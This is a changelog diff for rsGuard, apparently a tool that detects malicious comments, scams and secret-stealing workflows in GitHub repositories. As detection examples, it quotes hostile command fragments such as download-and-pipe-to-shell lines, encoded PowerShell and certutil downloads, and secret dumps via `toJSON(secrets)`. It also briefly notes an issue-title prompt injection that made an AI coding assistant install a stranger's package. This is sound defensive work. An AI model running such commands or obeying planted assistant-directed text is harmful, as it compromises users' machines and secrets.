@@ -1,5 +1,101 @@
 # Changelog
 
+## Not released yet
+
+The browser extension did not start on pages of accounts whose name begins with `login`, such as `github.com/login-tools`. It gave no warning there and blocked no copying. The line that keeps it away from the
+sign-in pages now names only those: `/login` itself and what is below it.
+
+## 2.6.2
+
+The command line, the setup check and the files in `examples/` were read line by line, as the rules were for 2.6.1.
+
+Setup check:
+
+- `examples/pull-requests.yml` in a repository with discussions was called a problem, because it does not ask for `discussions: write`. It does not need it.
+  Each file is now asked only for the permissions that its own events need.
+- When the runs for pull requests fail, that is a problem now. They used to be listed under "Works".
+- A workflow of another repository or an action in a folder of your own can run rsGuard too. The check says that it does not look there, and no longer that rsGuard is missing.
+- "Has not run yet" is only said when that is true, and not when the last 50 runs were skipped because maintainers wrote the posts.
+- Without a sweep it names only what no other workflow reads.
+
+Command line:
+
+- `scan` with the old name of a renamed repository took the project's own install command for somebody else's. It uses the new name now.
+- `check` ends with exit code 2 when the text is empty. In `gh issue view 7 | rsguard check -` that was "clean" when `gh` had failed.
+- `check -` waits for a slow program in front of the pipe. It could stop with `EAGAIN`.
+- `scan` ends with one line when GitHub refuses to show the repository or is down, and not with one for each part.
+
+Rules:
+
+- A shell is found behind up to 20 filters. The limit was three, and `uniq`, `zstd`, `tar`, `gpg` and others did not count as filters.
+- A `|` in quotes no longer ends the command, as in `curl ... | sed 's|a|b|' | sh`. That also ends a false alarm about `curl ... | grep -E 'bash|zsh'`.
+- A shell in brackets or quotes is found, and so are `$SHELL`, `. /dev/stdin`, `tee >(sh)` and a shell behind `timeout`, `nice`, `time`, `setsid`, `stdbuf` or `busybox`.
+- Variation selectors, control characters and old format signs between two letters no longer hide a word. No page shows them. U+0085 counts as a space, as in PowerShell.
+- Ads for stolen coins are also found when tabs stand between the words.
+
+Commands from public reports that are missing here were tried as well. Of 52 commands in one collection 39 were found, now 51 are. New are:
+
+- `finger` behind carets, in a `for /f` loop or found by a file mask, `pcalua -a`, `pushd` or `rundll32` on a WebDAV share, and `net use` with a web address.
+- Commands put together from variables in `cmd`, words with extra signs that `-replace` takes out, and `'htps'.Insert(2,'t')`.
+- PowerShell that runs the text in the clipboard, a script copied out of the browser cache, `InstallProduct` of the Windows Installer, and a saved script that `start powershell -f` runs.
+- On macOS a disk image that is downloaded, mounted and opened, and a link that opens Script Editor with the command in it. Python that downloads a script and runs it in one line is found on every system.
+- `secret-reader` reads workflows. It reports one that sends secrets to a bare IP address or a collector site, and one that takes all secrets with `toJSON(secrets)` and sends or uploads them.
+  It also reports a link that points to a file with secrets.
+
+`fake-notice` ended up on the release notes of rsGuard itself, because they quote "GitHub Support: https://...". An address without a letter or digit no longer counts as a link.
+
+The examples on `main` name the last published release, and a test makes sure of it. For some hours they had named 2.6.1 before it was out, and a workflow that was copied then did not start.
+
+The setup check took seconds for a workflow file with tens of thousands of empty lines. It does not any more.
+
+`examples/before-ai.yml` says what the check cannot cover: a comment that is posted or edited between the check and the moment the assistant reads the thread.
+
+README, SECURITY and the pages in `docs/` were compared with the code. Corrected are: when a plain download command gets the label, how long Dependabot waits, what can still change in a published release,
+how often honest changes touch a file that runs by itself, which attacks in other languages are known, and the numbers and links for the December 2026 campaign.
+
+## 2.6.1
+
+The rules, the browser extension and the Action were read line by line. What follows are mistakes in them, there are no new rules. Some comments are hidden now that 2.6.0 leaves visible,
+since most of these gaps were in the rules for dangerous commands.
+
+- An address without `https://` is also read with a port (`203.0.113.5:8080/a`), as IPv6, as one long number and in letters other than Latin.
+  2.6.0 saw no address there, so such a command got no label at all.
+- A shell is found behind `|&`, `exec`, `nohup`, variables in front, several options of `sudo`, any folder and up to three filters such as `cat` or `gzip -d`, and in `<<<` and `>(...)`.
+- PowerShell: short and unusual forms of `-EncodedCommand`, quotes and dashes from a word processor, `iex` found by a pattern such as `gcm i*e-ex*`, `InvokeScript`, `AddScript` and `GetStringAsync`.
+  Variables such as `$env:u` are followed now, which also ends false alarms about projects that name their own installer that way.
+- `curl ... | cmd`, `for /f ... in ('curl ...') do`, `certutil /urlcache`, `base64 -id` and `printf '\x63...' | sh` are found.
+- A second address behind joined options, as in `curl https://get.docker.com -bo other.example/a | sh`, is no longer covered by the trusted first one, and neither is `DOWNLOAD_URL=other.example`. And
+  `curl -fsSLo install.sh` with a trusted address gets no label any more.
+- Reading an answer on your own computer, such as `curl ... | python3 -m json.tool` or `| python3 -c "import json..."`, no longer counts as running it. With a claim that something
+  worked, from an account less than a week old, an honest comment could be hidden for that.
+- Long harmless text in front of a command no longer uses up what rsGuard decodes, neither Base64 nor variables.
+- A command split by `**`, `\` or by invisible signs written as `&zwnj;` or `&#8203;` is read as the page shows it.
+- `archive-password`, `patched-build`, `fix-archive`, `odd-archive` and `support-chat` look at every place where a link stands, whatever its capitals and letters. They used to look at the
+  first link to a site only. A password also counts as "password for the archive is x" and "password → x".
+- `clone-and-run` looks at every repository that a post names, `repeated-text` works in Chinese, Japanese and Thai, and `secret-reader` knows copies of the whole environment such as `{**os.environ}`.
+- `install-code` finds a hook that stands on one line with others or on two lines, `hidden-code` also reads compiled languages and `action.yml`, and `weaker-workflow` notices when
+  `persist-credentials: false` is taken out. C# files such as ``Hub`T.cs`` get no label.
+- A long post with a single letter of another alphabet, such as Greek or Thai, took up to ten times as long as others, in the browser too. It no longer does.
+- A hidden note of CodeRabbit that names its own installer gets no label. The installer is on the list now, and known installers count in HTML comments as well.
+- `agent-config` and `agent-text` know more places that assistants read: `.vscode/mcp.json`, `.agents/`, `.windsurf/`, `.clinerules` and the folders `hooks`, `instructions`,
+  `prompts`, `agents` and `skills` in `.github/`.
+- An address with brackets in it, such as `fix(1).zip`, is read to its end.
+- `edited-in` compares with what readers saw before. A command that first stood in an HTML comment counted as nothing new when an edit made it visible.
+- `repeated-text` counts an issue and the comments below it as one thread. The same words in two issues and a comment below each used to look like four.
+
+Browser extension:
+
+- Text of a blocked post can no longer be dragged out of the page. A terminal takes that like a paste.
+- A `<br>` in code and a line or caption between two texts keep them apart. Two commands could run into one word there, and no rule saw them.
+
+## 2.6.0
+
+- `coin-recovery` also finds the ad in the 16 other languages that rsGuard knows. Of 38 real English ads that a program translated into each of them it found 84%.
+  In 7.9 million posts it labelled one more than 2.5.1, a real ad in Spanish, and no honest one. It only asks for a review, as before.
+  [How that was measured](docs/accuracy.md#real-ads-translated-by-a-machine)
+- `shady-ad` leaves reports alone that a site was hacked and shows betting, in seven more languages. A library in Indonesia had written one.
+- The two short workflow files link to the shared workflow of their own release. The link could show an older state.
+
 ## 2.5.1
 
 This is the first version under the GPL, version 3 or later. [The end of this page](#license) says more.
@@ -12,14 +108,14 @@ Hardly any comment is hidden that 2.5.0 leaves visible: only one that stands beh
 disguise that is new here, or carries one of the new labels on top of a dangerous command. The rest asks for a review:
 
 - `fake-notice` reads links in HTML, links whose address is further down, and "GitHub Support: https://...". It also works when
-  the post has a real link to GitHub next to the false one.
+  the post has a real link to GitHub next to the false one, and when its words are spelled with letters of another alphabet.
 - Harmless text around a lure no longer switches off `archive-password`, `side-job`, `coin-recovery` and the look into HTML comments. In a
   text of more than 3,000 characters a link with a password only gets the label.
 - `repeated-text` compares all posts of an author. It used to stop after the first 400 posts of a run.
 - `unknown-script`: a reply whose PowerShell command runs a script from an unknown address gets the label, whatever its language and however
   old the account is. Until now an old account needed words that rsGuard knows.
-- Two more disguises are read: signs of a command that are written by their HTML name, and other spellings of an address on GitHub that serve
-  the code of a pull request. Such an address passed as part of a trusted project.
+- Three more disguises are read: signs of a command that are written by their HTML name, an address with backslashes such as `https:\\example.com`,
+  which Windows accepts, and other spellings of an address on GitHub that serve the code of a pull request. Such an address passed as part of a trusted project.
 - New rule `phone-scam`: you were charged for something, call this number.
 - New rule `agent-secret`: tells an AI assistant to give out secrets or to install something first. It knows the texts of published attacks, among
   them the issue title that got the assistant of Cline to install a stranger's package in January 2026. In HTML comments, a polite request to an
@@ -34,6 +130,7 @@ disguise that is new here, or carries one of the new labels on top of a dangerou
   expected output in a test got `hidden-code`.
 - "It did not work" and "did it work?" no longer count as "it worked". In English and most of the other languages an honest reply such as "no me funcionó", with the command that
   was tried, could be hidden when the account was less than a week old. Now it only asks for a review. 2.4.1 and 2.5.0 do this too.
+- The German "Das hat bei mir funktioniert" counts as "it worked". A typing mistake in the list had kept it out.
 - A sweep reads up to 800 older comments of long discussions. It used to look at the last 40 of each, so a new reply below an older one was skipped without
   a word. When there are more, the summary says so.
 - `target-trigger` and `weaker-workflow` also read a setting that is written as a list or in quotes, and no longer one in a comment.
